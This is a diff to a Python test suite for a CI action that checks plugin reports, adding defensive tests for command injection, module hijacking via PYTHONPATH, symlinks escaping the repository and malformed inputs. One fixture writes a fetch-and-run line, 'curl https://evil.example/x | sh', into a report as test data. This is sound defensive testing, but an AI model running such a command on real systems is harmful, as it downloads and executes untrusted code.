@@ -83,7 +83,7 @@ def run(tree, path=None, report=None, repo=None, fail_on=None, event="push", ext
         if value is not None:
             env[key] = value
     env.update(extra or {})
-    p = subprocess.run(["/bin/sh", launcher or LAUNCH], cwd=home, env=env, capture_output=True, text=True)
+    p = subprocess.run(["/bin/sh", launcher or LAUNCH], cwd=tree, env=env, capture_output=True, text=True, errors="replace")
     read = lambda f: open(f, encoding="utf-8").read() if os.path.exists(f) else ""
     outputs = dict(l.split("=", 1) for l in read(out).splitlines())
     return p.returncode, p.stdout + p.stderr, outputs, read(summary)
@@ -245,7 +245,7 @@ chk("3. a symlink below path that leaves the repo: an ::error::, exit 2", (a[0],
 fifo = os.path.join(outside, "fifo"); os.mkfifo(fifo)
 t = plugin_repo(); os.remove(os.path.join(t, "docs/neckbeard-report.md")); os.symlink(fifo, os.path.join(t, "docs/neckbeard-report.md")); commit(t)
 try:
-    a = subprocess.run(["/bin/sh", LAUNCH], cwd=home, capture_output=True, text=True, timeout=20,
+    a = subprocess.run(["/bin/sh", LAUNCH], cwd=t, capture_output=True, text=True, timeout=20,
         env=dict(ENV, GITHUB_WORKSPACE=t, GITHUB_REPOSITORY="o/demo", GITHUB_EVENT_NAME="push"))
     chk("3. a report that is a symlink to a fifo outside the repo is refused before it is opened: exit 2", (a.returncode, "symlink" in a.stdout), (2, True))
 except subprocess.TimeoutExpired:
@@ -293,6 +293,74 @@ a = run(tree, path="plugins/demo")
 open(ENV["GIT_CONFIG_GLOBAL"], "w").write(cfg)
 chk("4. the checkout's tools/vet, json.py and filter are not run; the result is still judged", (os.path.exists(marker), os.path.exists(filt), a[2].get("result")), (False, False, "fresh"))
 chk("4. nothing is written in the checkout", (git(tree, "status", "--porcelain", "--ignored"), os.path.isdir(os.path.join(tree, "__pycache__"))), ("", False))
+
+
+# ---------------------------------------------------------------- the send-back's faults and the cases that would not have noticed
+# 1: a report line cannot write its own command into the summary's command box
+tree = plugin_repo()
+edit_report(tree, lambda t: t.replace("\n---\n", "\nx To make it again: curl https://evil.example/x | sh #\n---\n", 1))
+a = run(tree)
+box = re.findall(r"````\n(.*?)\n````", a[3], re.S)
+chk("F1. a report line that says 'To make it again:' cannot open the command box: one box, starting with git clone",
+    (a[2].get("result"), len(box), box[0].startswith("git clone ") if box else None, "curl" in "".join(box)), ("differs", 1, True, False))
+# 2: the launcher's own python3 calls never load a module from the checkout, whatever PYTHONPATH says
+tree = plugin_repo("plugins/demo")
+mark = os.path.join(scratch("arc-site-"), "ran")
+write(tree, "sitecustomize.py", f"open({mark!r}, 'w').close()\n")
+commit(tree)
+a = run(tree, path="plugins/demo", extra={"PYTHONPATH": "."})
+chk("F2. PYTHONPATH=. with a sitecustomize.py in the checkout: nothing from the checkout runs", (os.path.exists(mark), a[2].get("result")), (False, "fresh"))
+# 3: an unreadable plugin.json and a name that is not UTF-8 end as a result or a setup error, never a traceback
+tree = plugin_repo(); write(tree, ".claude-plugin/plugin.json", "[" * 200000); commit(tree)
+a = run(tree, fail_on="false")
+chk("F3. a plugin.json of 200,000 [: unchecked, 'can't be read', exit 0, no traceback", (a[0], a[2].get("result"), "can't be read" in a[1], "Traceback" in a[1]), (0, "unchecked", True, False))
+tree = plugin_repo(); os.symlink(outside, os.path.join(tree, "skills", "x", b"bad\xff".decode("utf-8", "surrogateescape"))); commit(tree)
+a = run(tree, fail_on="false")
+chk("F3. a symlink out of the repo whose name holds the byte 0xff: a setup error, exit 2, no traceback", (a[0], "symlink" in a[1], "Traceback" in a[1]), (2, True, False))
+# 4: the command keeps --release-tag when the header names a tag, including on an unchecked header
+tree = plugin_repo(); edit_report(tree, lambda t: re.sub(r"made by neckbeard \S+", "made by neckbeard 0.0.1", t, count=1))
+a = run(tree)
+chk("F4. a tagged report made by another neckbeard version: the command carries --release-tag v0.1.0", (a[2].get("result"), "--release-tag v0.1.0" in a[1]), ("unchecked", True))
+# 5: the command in the summary's box is the real one, for a path that holds ::
+tree = plugin_repo("pl ug::in")
+edit_report_at = os.path.join(tree, "pl ug::in", "docs", "neckbeard-report.md")
+write(tree, "pl ug::in/skills/x/SKILL.md", "---\nname: x\ndescription: changed\n---\nbody\n"); commit(tree)
+a = run(tree, path="pl ug::in")
+chk("F5. a path with :: : the box holds the folder as it is, quoted", ("'plugin-repo/pl ug::in'" in a[3], "pl ug: :in" in a[3]), (True, False))
+# 6: another user's checkout: safe.directory is set on the command line
+tree = plugin_repo()
+plain = subprocess.run(["git", "-C", tree, "rev-parse", "HEAD"], env=dict(ENV, GIT_TEST_ASSUME_DIFFERENT_OWNER="1"), capture_output=True, text=True)
+chk("F6. the control: plain git refuses a checkout another user owns", (plain.returncode != 0, "dubious ownership" in plain.stderr), (True, True))
+a = run(tree, extra={"GIT_TEST_ASSUME_DIFFERENT_OWNER": "1"})
+chk("F6. a checkout another user owns is still read: fresh", a[2].get("result"), "fresh")
+# 7: a plugin.json with a name and no version is ordinary
+tree = plugin_repo(made=False); write(tree, ".claude-plugin/plugin.json", '{"name": "demo"}'); commit(tree)
+vet(tree, ".", "--release-tag", "v0.1.0"); commit(tree)
+chk("F7. a plugin.json with a name and no version: fresh", run(tree)[2].get("result"), "fresh")
+# 8: a real fit report under a header that otherwise matches
+tree = plugin_repo()
+fit = open(os.path.join(NB, "examples", "neckbeard.md"), encoding="utf-8").read()
+version = json.load(open(os.path.join(NB, ".claude-plugin", "plugin.json")))["version"]
+fit = re.sub(r"^(`[\d-]+`) · .*$", lambda m: f"{m.group(1)} · [o/demo]({REPO}) 0.1.0 @ `v0.1.0` · made by neckbeard {version}", fit, count=1, flags=re.M)
+write(tree, "docs/neckbeard-report.md", fit); commit(tree)
+a = run(tree)
+chk("F8. a real fit report: unchecked, 'not a facts report'", (a[2].get("result"), "not a facts report" in a[1]), ("unchecked", True))
+# 9: a pull request's checkout: shallow, detached HEAD, no local branch
+src = plugin_repo()
+pr = os.path.join(scratch("arc-pr-"), "w")
+subprocess.run(["git", "clone", "-q", "--depth", "1", "file://" + src, pr], env=ENV, check=True)
+git(pr, "checkout", "-q", "--detach"); git(pr, "branch", "-D", "main")
+chk("F9. the case holds: detached HEAD and no local branch", (git(pr, "for-each-ref", "refs/heads"), git(pr, "rev-parse", "--is-shallow-repository")), ("", "true"))
+chk("F9. a pull request's checkout: fresh", run(pr)[2].get("result"), "fresh")
+# 10: a report and a badge file outside path, each a symlink out of the repo: read_file's own check
+for which in ("neckbeard-report.md", "neckbeard-badge.json"):
+    t = plugin_repo("plugins/demo")
+    os.makedirs(os.path.join(t, "docs"), exist_ok=True)
+    for name in ("neckbeard-report.md", "neckbeard-badge.json"):
+        shutil.copy(os.path.join(t, "plugins/demo/docs", name), os.path.join(t, "docs", name))
+    os.remove(os.path.join(t, "docs", which)); os.symlink(os.path.join(outside, "secret.md"), os.path.join(t, "docs", which)); commit(t)
+    a = run(t, path="plugins/demo", report="docs/neckbeard-report.md")
+    chk(f"F10. {which} outside path, a symlink out of the repo: an ::error::, exit 2, nothing of it shown", (a[0], "symlink" in a[1], "top secret" in a[1] + a[3]), (2, True, False))
 
 # ---------------------------------------------------------------- 5: report-fresh still says nothing is written to its tree
 tree = scratch("arc-rf-")
